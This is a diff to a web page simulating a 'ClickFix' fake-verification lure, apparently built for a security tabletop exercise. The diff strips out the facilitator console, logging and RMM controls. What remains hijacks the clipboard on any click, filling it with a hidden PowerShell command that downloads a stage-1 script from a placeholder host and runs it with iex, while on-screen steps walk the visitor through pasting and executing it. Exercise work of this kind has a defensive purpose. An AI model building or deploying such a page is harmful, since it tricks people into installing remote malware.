@@ -188,62 +188,6 @@
   .w-brand{display:flex;align-items:center;gap:6px}
   .w-brand svg{color:var(--accent)}
 
-  /* ---------- Facilitator console ---------- */
-  .fac{
-    position:fixed;top:0;right:0;bottom:0;width:min(370px,94vw);z-index:10;
-    background:#14171E;border-left:1px solid #242A37;color:#C7CEDA;
-    padding:20px;transform:translateX(100%);transition:transform .28s ease;
-    display:flex;flex-direction:column;overflow:hidden;
-  }
-  .fac.open{transform:none}
-  .fac-head{margin-bottom:18px}
-  .fac-head strong{font-size:14px;font-weight:600;display:block}
-  .fac-head span{font:400 11px 'IBM Plex Mono',monospace;color:#7D8698;display:block;margin-top:3px}
-  .fac-label{
-    display:block;font:600 10.5px 'IBM Plex Mono',monospace;color:#8B94A3;
-    text-transform:uppercase;letter-spacing:.09em;margin:14px 0 7px;
-  }
-  .fac textarea{
-    width:100%;background:#0F1218;border:1px solid #2A3140;color:#D7DEE9;
-    font:400 12px/1.55 'IBM Plex Mono',monospace;padding:10px;border-radius:8px;
-    resize:vertical;outline:none;transition:border-color .15s;
-  }
-  .fac textarea:focus{border-color:var(--accent)}
-  .fac-actions{display:flex;gap:8px;margin-top:10px}
-  .fac-btn{
-    background:#1C212B;border:1px solid #2E3646;color:#C7CEDA;padding:7px 13px;
-    border-radius:7px;font:500 12px 'IBM Plex Sans',sans-serif;cursor:pointer;transition:.15s;
-  }
-  .fac-btn:hover{border-color:#45516b;color:#fff}
-  .fac-btn.primary{background:var(--accent);border-color:var(--accent);color:#fff}
-  .fac-btn.primary:hover{background:#15488F}
-  .fac-msg{font:400 11px 'IBM Plex Mono',monospace;color:#7D8698;min-height:15px;margin-top:9px}
-  .fac-stats{display:flex;gap:8px;margin-top:16px;flex-wrap:wrap}
-  .stat-chip{
-    background:#10141B;border:1px solid #232833;border-radius:7px;padding:6px 10px;
-    font:500 11px 'IBM Plex Mono',monospace;color:#9AA6BB;
-  }
-  .stat-chip b{color:#E4E9F1;font-weight:500}
-  .fac-log{
-    flex:1;min-height:120px;overflow-y:auto;background:#0F1218;border:1px solid #232833;
-    border-radius:8px;padding:10px 12px;font:400 11px/1.7 'IBM Plex Mono',monospace;
-  }
-  .log-entry.info{color:#7D8698}
-  .log-entry.ok{color:#6FBF8E}
-  .log-entry.warn{color:#D9A441}
-  .log-entry.bad{color:#E06A5A}
-  .fac-hint{font:400 11px 'IBM Plex Mono',monospace;color:#5A6474;margin-top:12px}
-  .fac-hint b{color:#8B94A3;border:1px solid #2E3646;border-bottom-width:2px;border-radius:4px;padding:0 5px;font-weight:500}
-
-  .fac-tab{
-    position:fixed;right:0;top:50%;transform:translateY(-50%);z-index:9;
-    background:#14171E;border:1px solid #2E3646;border-right:none;border-radius:8px 0 0 8px;
-    color:#8B94A3;font:500 10px 'IBM Plex Mono',monospace;letter-spacing:.14em;
-    padding:14px 7px;cursor:pointer;writing-mode:vertical-rl;transition:.2s;
-  }
-  .fac-tab:hover{color:#E4E9F1;border-color:#45516b}
-  .fac-tab.open{opacity:0;pointer-events:none}
-
   @media (max-width:430px){
     .pause-pill{font-size:11px;padding:7px 11px}
     .w-sub{display:none}
@@ -381,43 +325,6 @@
     </div>
   </div>
 
-  <!-- ============ Facilitator console (players never need this) ============ -->
-  <aside class="fac" id="facPanel">
-    <div class="fac-head">
-      <strong>Facilitator Console</strong>
-      <span>Tabletop exercise &middot; press F to toggle</span>
-    </div>
-
-    <label class="fac-label" for="facRmm">RMM module</label>
-    <div style="display:flex;gap:8px;align-items:center">
-      <select id="facRmm" style="flex:1;background:#0F1218;border:1px solid #2A3140;color:#D7DEE9;font:400 12px 'IBM Plex Mono',monospace;padding:8px;border-radius:8px"></select>
-      <button class="fac-btn primary" id="facRmmSwitch" type="button">Switch</button>
-    </div>
-    <div class="fac-msg" id="facRmmMsg"></div>
-
-    <label class="fac-label" for="facPayload">Clipboard payload (what the victim pastes)</label>
-    <textarea id="facPayload" rows="4" spellcheck="false"></textarea>
-
-    <div class="fac-actions">
-      <button class="fac-btn primary" id="facApply" type="button">Apply</button>
-      <button class="fac-btn" id="facTestCopy" type="button">Test copy</button>
-      <button class="fac-btn" id="facReset" type="button">Reset</button>
-    </div>
-    <div class="fac-msg" id="facMsg"></div>
-
-    <div class="fac-stats">
-      <span class="stat-chip">Copy attempts: <b id="statAttempts">0</b></span>
-      <span class="stat-chip">Successful: <b id="statSuccess">0</b></span>
-      <span class="stat-chip">Session: <b id="statUptime">0:00</b></span>
-    </div>
-
-    <div class="fac-label">Event log</div>
-    <div class="fac-log" id="facLog"></div>
-
-    <div class="fac-hint">Press <b>F</b> or click the edge tab to hide this panel</div>
-  </aside>
-  <button class="fac-tab" id="facTab" type="button">TTX</button>
-
 <script>
 /* ═══════════════════════════════════════════════════════════════════════
    ██  EDIT HERE — THE COMMAND COPIED TO THE VICTIM'S CLIPBOARD  ██
@@ -443,8 +350,6 @@
    ═══════════════════════════════════════════════════════════════════════ */
 let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr http://YOUR-HOST:8000/ttx/stage1.ps1 -useb | iex"`;
 
-const DEFAULT_PAYLOAD = PAYLOAD_COMMAND; // used by the Reset button
-
 /* ------------------------------------------------------------------ */
 /* Element references                                                  */
 /* ------------------------------------------------------------------ */
@@ -457,16 +362,6 @@ const expiredNote = document.getElementById('expiredNote');
 const stepsOl     = document.getElementById('steps');
 const steps       = [...document.querySelectorAll('.step')];
 
-const facPanel    = document.getElementById('facPanel');
-const facTab      = document.getElementById('facTab');
-const facPayload  = document.getElementById('facPayload');
-const facMsg      = document.getElementById('facMsg');
-const facLog      = document.getElementById('facLog');
-const statAttempts= document.getElementById('statAttempts');
-const statSuccess = document.getElementById('statSuccess');
-const statUptime  = document.getElementById('statUptime');
-
-facPayload.value = PAYLOAD_COMMAND;
 
 /* ------------------------------------------------------------------ */
 /* Simulation state                                                    */
@@ -480,26 +375,8 @@ let lastCopyOk = false;
 let lastBlurLog = 0;
 let cycleTimer = null;
 
-/* ------------------------------------------------------------------ */
-/* Event log (facilitator only)                                        */
-/* ------------------------------------------------------------------ */
-function log(kind, msg){
-  const t = new Date().toLocaleTimeString('en-GB', {hour12:false});
-  const row = document.createElement('div');
-  row.className = 'log-entry ' + kind;
-  row.textContent = '[' + t + '] ' + msg;
-  facLog.prepend(row);
-  while (facLog.children.length > 60) facLog.lastChild.remove();
-}
-function updateStats(){
-  statAttempts.textContent = attempts;
-  statSuccess.textContent  = successes;
-  statUptime.textContent   = fmt(sessionSeconds);
-}
-function fmt(s){
-  s = Math.max(0, Math.floor(s));
-  return Math.floor(s/60) + ':' + String(s%60).padStart(2,'0');
-}
+function log(){}
+function updateStats(){}
 
 /* ------------------------------------------------------------------ */
 /* Clipboard engine — modern API first, legacy fallback second          */
@@ -667,7 +544,6 @@ function stopCycle(){
 /* (exactly how live ClickFix pages behave — one misclick is enough)   */
 /* ------------------------------------------------------------------ */
 document.addEventListener('pointerdown', e => {
-  if (e.target.closest('.fac, .fac-tab')) return; // facilitator UI is safe
   attemptCopy('Page click');
 });
 
@@ -682,28 +558,11 @@ window.addEventListener('blur', () => {
 });
 
 /* ------------------------------------------------------------------ */
-/* Keyboard: F toggles the console; step keys also work while      */
-/* narrating live on the page (useful when walking the table through it) */
+/* Keyboard: step keys work while narrating live on the page           */
 /* ------------------------------------------------------------------ */
 document.addEventListener('keydown', e => {
-  if (document.activeElement === facPayload){
-    if (e.key === 'Escape') facPayload.blur();
-    return; // don't hijack typing in the payload box
-  }
-  const k = e.key.toLowerCase();
-
-  if (k === 'f' && !e.ctrlKey && !e.altKey && !e.metaKey){
-    facPanel.classList.toggle('open');
-    facTab.classList.toggle('open');
-    if (facPanel.classList.contains('open')) lazyLoadFacApi();
-    return;
-  }
-  if (e.key === 'Escape' && facPanel.classList.contains('open')){
-    facPanel.classList.remove('open');
-    facTab.classList.remove('open');
-    return;
-  }
   if (state === 'verifying'){
+    const k = e.key.toLowerCase();
     if (e.key === 'Meta')                       markStepDone(0, 'Win key pressed on page');
     if (e.ctrlKey && k === 'v')                 markStepDone(1, 'Ctrl+V pressed on page');
     if (e.key === 'Enter')                      markStepDone(2, 'Enter pressed on page');
@@ -717,106 +576,6 @@ function markStepDone(idx, msg){
   }
 }
 
-/* ------------------------------------------------------------------ */
-/* Facilitator console buttons                                          */
-/* ------------------------------------------------------------------ */
-facTab.addEventListener('click', () => {
-  facPanel.classList.add('open');
-  facTab.classList.add('open');
-  lazyLoadFacApi();
-});
-
-document.getElementById('facApply').addEventListener('click', () => {
-  PAYLOAD_COMMAND = facPayload.value.replace(/\n/g, ' ').trim();
-  facMsg.textContent = 'Applied — the next copy uses this payload.';
-  log('info', 'Payload changed by facilitator (now ' + PAYLOAD_COMMAND.length + ' chars)');
-});
-
-document.getElementById('facTestCopy').addEventListener('click', () => {
-  copyPayload('Facilitator test copy');
-  facMsg.textContent = 'Test copy run — result is in the event log.';
-});
-
-document.getElementById('facReset').addEventListener('click', () => {
-  PAYLOAD_COMMAND = DEFAULT_PAYLOAD;
-  facPayload.value = DEFAULT_PAYLOAD;
-  attempts = 0; successes = 0; sessionSeconds = 0;
-  facLog.innerHTML = '';
-  facMsg.textContent = '';
-  resetWidget();
-  updateStats();
-  log('info', 'Simulation reset — payload and counters restored');
-});
-
-/* ------------------------------------------------------------------ */
-/* RMM module switcher (talks to the facilitator API on localhost:3000) */
-/* ------------------------------------------------------------------ */
-const FAC_API = 'http://localhost:3000';
-const facRmm = document.getElementById('facRmm');
-const facRmmMsg = document.getElementById('facRmmMsg');
-let facCurrentTool = '';
-
-async function loadRmmTools(){
-  try {
-    const [toolsRes, statusRes] = await Promise.all([
-      fetch(FAC_API + '/api/tools'),
-      fetch(FAC_API + '/api/status'),
-    ]);
-    if (!toolsRes.ok) throw new Error('API unavailable');
-    const tools = await toolsRes.json();
-    const st = statusRes.ok ? await statusRes.json() : {};
-    facCurrentTool = st.tool_id || '';
-    facRmm.replaceChildren();
-    for (const t of tools) {
-      const opt = new Option(t.name + (t.payload_present ? '' : ' ⚠ no payload'), t.id);
-      facRmm.append(opt);
-    }
-    facRmm.value = facCurrentTool;
-    log('info', 'RMM modules loaded — active: ' + (facCurrentTool || 'unknown'));
-  } catch(e) {
-    facRmm.replaceChildren(new Option('Could not reach facilitator API', ''));
-    log('warn', 'Could not load RMM tools: ' + e.message);
-  }
-}
-
-document.getElementById('facRmmSwitch').addEventListener('click', async () => {
-  const toolId = facRmm.value;
-  if (!toolId) return;
-  if (toolId === facCurrentTool) { facRmmMsg.textContent = 'Already active.'; return; }
-  facRmmMsg.textContent = 'Switching…';
-  document.getElementById('facRmmSwitch').disabled = true;
-  try {
-    const res = await fetch(FAC_API + '/api/switch-rmm', {
-      method: 'POST',
-      headers: {'Content-Type': 'application/json'},
-      body: JSON.stringify({tool: toolId}),
-    });
-    const data = await res.json();
-    if (data.ok) {
-      facCurrentTool = toolId;
-      facRmmMsg.textContent = '✓ ' + data.message;
-      log('ok', 'Switched RMM to ' + toolId);
-    } else {
-      facRmmMsg.textContent = '✗ ' + data.error;
-      log('bad', 'RMM switch failed: ' + data.error);
-    }
-  } catch(e) {
-    facRmmMsg.textContent = '✗ ' + e.message;
-    log('bad', 'RMM switch error: ' + e.message);
-  }
-  document.getElementById('facRmmSwitch').disabled = false;
-});
-
-let facApiLoaded = false;
-function lazyLoadFacApi(){
-  if (facApiLoaded) return;
-  facApiLoaded = true;
-  loadRmmTools();
-}
-
-/* boot */
-log('info', 'Console ready — the device is armed. Any click copies the payload.');
-updateStats();
 </script>
 </body>
 </html>
